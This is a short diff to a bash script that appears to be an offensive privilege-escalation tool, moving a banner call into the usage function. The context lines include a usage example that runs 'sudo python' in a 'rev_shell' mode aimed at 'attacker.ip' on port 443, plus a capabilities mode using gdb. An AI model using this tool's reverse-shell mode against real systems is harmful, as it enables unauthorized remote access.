@@ -20,6 +20,8 @@ function banner_logo() {
 }
 
 function usage() {
+    banner_logo
+
     echo "Usage: ./$(basename "$0") [--bin <binary>] [--mode <operation mode>]"
     echo -e '\n\033[37;1mExample:\033[0m ./script -b "sudo python" -m rev_shell -h attacker.ip -p 443'
     echo -e '         ./script -b "/home/test/gdb" -m capabilities'
@@ -474,6 +476,4 @@ main() {
 
     parse_args "$@"
 }
-
-banner_logo
 main "$@"
